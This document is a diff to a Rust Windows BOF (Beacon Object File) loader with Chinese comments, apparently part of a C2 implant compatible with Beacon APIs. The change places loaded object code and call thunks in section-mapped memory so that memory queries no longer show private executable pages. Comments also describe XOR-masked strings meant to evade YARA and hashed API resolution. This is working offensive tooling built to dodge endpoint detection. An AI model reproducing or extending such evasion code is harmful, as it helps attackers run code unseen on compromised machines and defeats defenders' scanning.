@@ -65,6 +65,53 @@ where
     Some(addr)
 }
 
+/// BOF 装载器使用的映像内存。
+///
+/// 优先用分页文件后备的段映射（`MEM_MAPPED`）：`VirtualQuery` 不再把它呈现为
+/// 私有可执行页（private RX）。映射失败时回落私有 RW 内存，保证功能不因
+/// 环境限制而中断。
+#[cfg(windows)]
+enum BofImageMemory {
+    /// `NtCreateSection` + `NtMapViewOfSection` 的映射视图，Drop 时解除映射。
+    Mapped(crate::nativecall::SectionView),
+    /// `NtAllocateVirtualMemory` 回退的私有内存（`MEM_PRIVATE`），Drop 时释放。
+    Private(*mut u8),
+}
+
+#[cfg(windows)]
+impl BofImageMemory {
+    /// 分配 `len` 字节 RW 内存；优先段映射。
+    fn alloc(len: usize) -> Option<Self> {
+        if let Some(view) = crate::nativecall::SectionView::alloc(len, std::ptr::null()) {
+            return Some(Self::Mapped(view));
+        }
+        warn!(len, "BOF: section mapping failed; falling back to private RW allocation");
+        // SAFETY: 只申请可读写内存；失败返回空指针由调用方处理。
+        let pointer = crate::nativecall::virtual_alloc(
+            len,
+            windows_sys::Win32::System::Memory::PAGE_READWRITE,
+        ) as *mut u8;
+        if pointer.is_null() { None } else { Some(Self::Private(pointer)) }
+    }
+
+    /// 区域基址。
+    fn base(&self) -> *mut u8 {
+        match self {
+            Self::Mapped(view) => view.base() as *mut u8,
+            Self::Private(pointer) => *pointer,
+        }
+    }
+}
+
+#[cfg(windows)]
+impl Drop for BofImageMemory {
+    fn drop(&mut self) {
+        if let Self::Private(pointer) = self {
+            crate::nativecall::virtual_free((*pointer).cast());
+        }
+    }
+}
+
 /// 兼容 API 命名段识别。
 ///
 /// 前缀常量用 XOR 掩码存放，避免在产物里留下可被 strings/YARA 直接命中的
@@ -286,9 +333,8 @@ pub fn coffee_execute(
 
     // ── Allocate memory for sections ────────────────────────────────────
 
-    // 所有节合并到一块连续分配里：节间按 4KB 页对齐，只需一次 VirtualAlloc /
-    // VirtualFree，也比逐节申请更不容易碎片化；节间距离天然在 ±2GB 内，
-    // REL32 重定位与近跳板可达性不再依赖多次分配的就近性。
+    // 所有节合并到一块连续区域：节间按 4KB 页对齐。近地址 arena 紧随其后放在
+    // 同一映射视图里，跳板与指针槽天然在 ±2GB 内，不再需要单独的可执行私页。
     let mut total_section_bytes: usize = 0;
     for sec in &plan.sections {
         let Some(total) = total_section_bytes.checked_add(sec.aligned_size) else {
@@ -303,16 +349,60 @@ pub fn coffee_execute(
         total_section_bytes = total;
     }
 
-    // 申请节映像区域：全空节时不分配，返回空指针由后续逻辑按零基址处理。
-    let section_region: *mut u8 = if total_section_bytes == 0 {
-        std::ptr::null_mut()
-    } else {
-        // SAFETY: 只申请可读写内存，大小已做溢出检查；失败返回空指针。
-        crate::nativecall::virtual_alloc(
-            total_section_bytes,
-            windows_sys::Win32::System::Memory::PAGE_READWRITE,
-        ) as *mut u8
+    /// 每个外部符号在 arena 里最多占一个 16 字节槽（8B 指针槽或 14B 跳板对齐）。
+    const NEAR_SLOT_BYTES: usize = 16;
+    /// 页大小：arena 长度向上取整到整页，保证映射视图边界清晰。
+    const ARENA_PAGE_BYTES: usize = 4096;
+    let near_slots_bytes = match plan
+        .external_symbols
+        .len()
+        .checked_add(1)
+        .and_then(|count| count.checked_mul(NEAR_SLOT_BYTES))
+    {
+        Some(bytes) => bytes,
+        None => {
+            return BofResult {
+                callbacks: vec![BofCallback {
+                    callback_type: BOF_COULD_NOT_RUN,
+                    payload: Vec::new(),
+                    request_id: 0,
+                }],
+            };
+        }
     };
+    let near_arena_bytes = (near_slots_bytes + ARENA_PAGE_BYTES - 1) & !(ARENA_PAGE_BYTES - 1);
+    let view_len = match total_section_bytes.checked_add(near_arena_bytes) {
+        Some(len) => len,
+        None => {
+            return BofResult {
+                callbacks: vec![BofCallback {
+                    callback_type: BOF_COULD_NOT_RUN,
+                    payload: Vec::new(),
+                    request_id: 0,
+                }],
+            };
+        }
+    };
+
+    // 全空节时不分配，返回空指针由后续逻辑按零基址处理。
+    let bof_memory: Option<BofImageMemory> = if total_section_bytes == 0 {
+        None
+    } else {
+        match BofImageMemory::alloc(view_len) {
+            Some(memory) => Some(memory),
+            None => {
+                return BofResult {
+                    callbacks: vec![BofCallback {
+                        callback_type: BOF_COULD_NOT_RUN,
+                        payload: Vec::new(),
+                        request_id: 0,
+                    }],
+                };
+            }
+        }
+    };
+    let section_region: *mut u8 =
+        bof_memory.as_ref().map_or(std::ptr::null_mut(), BofImageMemory::base);
     if total_section_bytes > 0 && section_region.is_null() {
         return BofResult {
             callbacks: vec![BofCallback {
@@ -322,6 +412,15 @@ pub fn coffee_execute(
             }],
         };
     }
+    // 近地址 arena 与节映像同属一块视图（或回退时的同一私有分配）。
+    let near_arena: *mut u8 = if bof_memory.is_some() {
+        // SAFETY: view_len 已按 total_section_bytes + near_arena_bytes 校验。
+        unsafe { section_region.add(total_section_bytes) }
+    } else {
+        std::ptr::null_mut()
+    };
+    let near_arena_len = if bof_memory.is_some() { near_arena_bytes } else { 0 };
+    let mut near_cursor: usize = 0;
 
     let mut section_bases: Vec<*mut u8> = Vec::with_capacity(plan.sections.len());
     let mut section_offset: usize = 0;
@@ -386,74 +485,34 @@ pub fn coffee_execute(
     // 有两类目标必须落在「调用点 ±2GB」内，否则 32 位位移被截断成垃圾页：
     //   1. `call rel32` 直呼的运行时辅助函数（`__chkstk` / `memcpy`）——用跳板；
     //   2. `call [rip+disp32]` 读的函数指针槽（`__imp_*`）——槽本身。
-    // ntdll 地址在 0x7FFE…，系统堆地址也不受控，所以两者都在 BOF 节附近自己分配。
+    // ntdll 地址在 0x7FFE…，系统堆地址也不受控，所以两者都放在紧邻 BOF 节的
+    // 同一个映射视图尾部（近地址 arena）。
     // 这正是本文件 fs BOF 曾炸在 `0x2380_093A6280` 的根因：`__chkstk` 被直接
     // 重定位到 ntdll，call rel32 截断后跳进非映像页。
-    const NEAR_PAGE_SIZE: usize = 4096;
-    /// 保守可达半径 1.75GB：给节间散布与 REL32 addend 留余量。
-    const REL32_SAFE_REACH: u64 = 0x7000_0000;
-    /// Windows 虚拟内存分配粒度 64KB（hint 必须按它对齐）。
-    const NEAR_ALLOC_GRANULARITY: u64 = 0x1_0000;
     /// 单条跳板长度：`jmp qword ptr [rip+0]`(6B) + 目标地址(8B)。
     const THUNK_SIZE: usize = 14;
 
-    // 所有非空节基址；新页必须同时对每一个都够得着。
-    let anchor_bases: Vec<u64> =
-        section_bases.iter().filter(|b| !b.is_null()).map(|&b| b as u64).collect();
-    let mut near_pages: Vec<*mut u8> = Vec::new();
-    let mut near_cursor: Option<(*mut u8, usize)> = None;
-
-    /// 在 BOF 节附近申请一页 RW（装配期只写不执行）：hint 从映像往外按 1MB 步长双向扫。
-    ///
-    /// 返回 null 表示 ±1.75GB 内找不到可分配页，调用方按 missing symbol 处理。
-    fn alloc_near_page(image_base: u64, anchors: &[u64], pages: &mut Vec<*mut u8>) -> *mut u8 {
-        const MAX_HINTS: u64 = 512;
-        const SCAN_STEP: u64 = 0x10_0000; // 每轮向外扩 1MB
-        let reachable = |addr: u64| anchors.iter().all(|&a| addr.abs_diff(a) < REL32_SAFE_REACH);
-        for step in 1..=MAX_HINTS {
-            for direction in [1i64, -1] {
-                let offset = (step * SCAN_STEP) as i64 * direction;
-                let hint = image_base.wrapping_add_signed(offset) & !(NEAR_ALLOC_GRANULARITY - 1);
-                if hint == 0 || !reachable(hint) {
-                    continue;
-                }
-                // 只申请内存，地址最终由系统决定；hint 仅表达偏好。
-                let page = crate::nativecall::virtual_alloc_hint(
-                    hint as usize as *const core::ffi::c_void,
-                    NEAR_PAGE_SIZE,
-                    windows_sys::Win32::System::Memory::PAGE_READWRITE,
-                ) as *mut u8;
-                if !page.is_null() {
-                    pages.push(page);
-                    return page;
-                }
-            }
-        }
-        std::ptr::null_mut()
-    }
-
-    /// 从近地址页切一块 16 字节对齐的空间；当前页满了自动续页。
+    /// 在近地址 arena 内顺序切一块 16 字节对齐的空间；空间不足返回 None，
+    /// 调用方按 missing symbol 处理。arena 与节映像同属一块视图，天然可达。
     fn near_alloc(
-        image_base: u64,
-        anchors: &[u64],
-        pages: &mut Vec<*mut u8>,
-        cursor: &mut Option<(*mut u8, usize)>,
+        arena: *mut u8,
+        arena_len: usize,
+        cursor: &mut usize,
         size: usize,
     ) -> Option<u64> {
         const SLOT_ALIGN: usize = 16;
         let need = (size + SLOT_ALIGN - 1) & !(SLOT_ALIGN - 1);
-        if let Some((page, used)) = *cursor
-            && used + need <= NEAR_PAGE_SIZE
-        {
-            *cursor = Some((page, used + need));
-            return Some(page as u64 + used as u64);
-        }
-        let page = alloc_near_page(image_base, anchors, pages);
-        if page.is_null() {
+        if arena.is_null() || need > arena_len {
             return None;
         }
-        *cursor = Some((page, need));
-        Some(page as u64)
+        let used = *cursor;
+        let end = used.checked_add(need)?;
+        if end > arena_len {
+            return None;
+        }
+        let addr = arena as u64 + used as u64;
+        *cursor = end;
+        Some(addr)
     }
 
     /// 写一条跳板：`jmp qword ptr [rip+0]` + 8 字节目标地址。
@@ -470,15 +529,9 @@ pub fn coffee_execute(
         }
     }
 
-    /// 在近地址页写一个指针槽（`call [rip+disp32]` 的落点），返回槽地址。
-    fn put_slot(
-        image_base: u64,
-        anchors: &[u64],
-        pages: &mut Vec<*mut u8>,
-        cursor: &mut Option<(*mut u8, usize)>,
-        value: u64,
-    ) -> Option<u64> {
-        let addr = near_alloc(image_base, anchors, pages, cursor, 8)?;
+    /// 在近地址 arena 写一个指针槽（`call [rip+disp32]` 的落点），返回槽地址。
+    fn put_slot(arena: *mut u8, arena_len: usize, cursor: &mut usize, value: u64) -> Option<u64> {
+        let addr = near_alloc(arena, arena_len, cursor, 8)?;
         // SAFETY: addr 是刚切出的 8 字节槽，未与其他分配重叠。
         unsafe {
             std::ptr::copy_nonoverlapping(
@@ -557,8 +610,7 @@ pub fn coffee_execute(
 
         // 已知的 Beacon 兼容 API 与本项目桥接导出：按哈希查表，产物里没有明文名。
         if let Some(func_addr) = resolve_beacon_api(sym_name) {
-            match put_slot(image_base, &anchor_bases, &mut near_pages, &mut near_cursor, func_addr)
-            {
+            match put_slot(near_arena, near_arena_len, &mut near_cursor, func_addr) {
                 Some(slot_addr) => {
                     resolved_imports.insert(sym_idx_key, slot_addr);
                 }
@@ -568,7 +620,7 @@ pub fn coffee_execute(
             // 未实现的兼容 API：解析为空槽（与原行为一致），不把整支 BOF 判成
             // 符号缺失；调用进空地址时由执行期异常兜底。
             warn!(symbol = %sym_name, "BOF: unresolved compatibility API, using null slot");
-            match put_slot(image_base, &anchor_bases, &mut near_pages, &mut near_cursor, 0) {
+            match put_slot(near_arena, near_arena_len, &mut near_cursor, 0) {
                 Some(slot_addr) => {
                     resolved_imports.insert(sym_idx_key, slot_addr);
                 }
@@ -592,13 +644,7 @@ pub fn coffee_execute(
                     proc.map(|addr| addr as usize as u64)
                 });
                 if let Some(addr) = resolved {
-                    match put_slot(
-                        image_base,
-                        &anchor_bases,
-                        &mut near_pages,
-                        &mut near_cursor,
-                        addr,
-                    ) {
+                    match put_slot(near_arena, near_arena_len, &mut near_cursor, addr) {
                         Some(slot_addr) => {
                             resolved_imports.insert(sym_idx_key, slot_addr);
                         }
@@ -630,13 +676,7 @@ pub fn coffee_execute(
                     None
                 });
                 if let Some(addr) = resolved {
-                    match put_slot(
-                        image_base,
-                        &anchor_bases,
-                        &mut near_pages,
-                        &mut near_cursor,
-                        addr,
-                    ) {
+                    match put_slot(near_arena, near_arena_len, &mut near_cursor, addr) {
                         Some(slot_addr) => {
                             resolved_imports.insert(sym_idx_key, slot_addr);
                         }
@@ -649,13 +689,7 @@ pub fn coffee_execute(
         } else if let Some(addr) = resolve_direct_runtime_symbol(sym_name) {
             // 直接调用形态（`call rel32`）：不能把 ntdll 的高地址写进位移，
             // 改指向紧贴 BOF 的跳板；跳板只是 `jmp [rip]`，调用语义不变。
-            match near_alloc(
-                image_base,
-                &anchor_bases,
-                &mut near_pages,
-                &mut near_cursor,
-                THUNK_SIZE,
-            ) {
+            match near_alloc(near_arena, near_arena_len, &mut near_cursor, THUNK_SIZE) {
                 Some(thunk) => {
                     write_thunk(thunk, addr);
                     resolved_imports.insert(sym_idx_key, thunk);
@@ -693,13 +727,7 @@ pub fn coffee_execute(
             request_id: 0,
         });
 
-        // Cleanup
-        if !section_region.is_null() {
-            crate::nativecall::virtual_free(section_region.cast());
-        }
-        for &page in &near_pages {
-            crate::nativecall::virtual_free(page.cast());
-        }
+        // bof_memory 在 return 时 Drop：段映射自动解除 / 回退私页自动释放。
 
         return BofResult { callbacks };
     }
@@ -813,11 +841,11 @@ pub fn coffee_execute(
 
         let _ = crate::nativecall::virtual_protect(section_bases[i].cast(), size, prot);
     }
-    // 跳板页收尾：装配期只申请 RW，执行前统一降成 RX（全程无 RWX 窗口）。
-    for &page in &near_pages {
+    // 跳板/指针槽 arena 收尾：与节映像同属一块映射视图，执行前统一降成 RX。
+    if near_arena_len > 0 {
         let _ = crate::nativecall::virtual_protect(
-            page.cast(),
-            NEAR_PAGE_SIZE,
+            near_arena.cast(),
+            near_arena_len,
             windows_sys::Win32::System::Memory::PAGE_EXECUTE_READ,
         );
     }
@@ -1001,14 +1029,8 @@ pub fn coffee_execute(
 
     // ── Cleanup ─────────────────────────────────────────────────────────
 
-    if !section_region.is_null() {
-        crate::nativecall::virtual_free(section_region.cast());
-    }
-
-    // 跳板与指针槽只在 BOF 执行期间有用，执行结束后随即释放。
-    for &page in &near_pages {
-        crate::nativecall::virtual_free(page.cast());
-    }
+    // bof_memory 在函数返回时 Drop：段映射（连同跳板 arena）自动解除，
+    // 回退路径的私有分配也会在这里释放。
 
     // Clear TLS pointer — the bof_output Vec is about to go out of scope.
     BOF_OUTPUT_TLS.with(|cell| cell.set(std::ptr::null_mut()));
